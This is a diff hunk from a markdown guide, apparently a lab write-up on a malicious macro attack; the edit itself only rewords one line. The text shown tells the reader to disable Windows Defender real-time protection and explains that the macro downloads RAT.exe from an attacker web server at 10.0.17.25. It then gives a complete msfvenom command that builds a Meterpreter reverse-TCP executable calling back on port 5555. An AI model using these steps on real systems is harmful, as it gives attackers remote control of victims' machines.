@@ -186,7 +186,7 @@ End Sub
 #### Ensure Real-Time Protection is off in Windows Defender 
 #### Two ports, two jobs:
 * Port 80 = the download port. The macro hardcodes http://10.0.17.25:80/RAT.exe, so my web server must listen on 80 and serve a file literally named `RAT.exe`.
-* LPORT (e.g. 5555) = the callback port. This is where the running payload connects back to your handler. It has nothing to do with port 80. Your 5555 is fine here.
+* LPORT (e.g. 5555) = the callback port. This is where the running payload connects back to your handler. It has nothing to do with port 80. The 5555 is fine here.
 #### Generate the payload named `RAT.exe` to match the macro’s URL:
 ```
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.25 LPORT=5555 -f exe -o RAT.exe
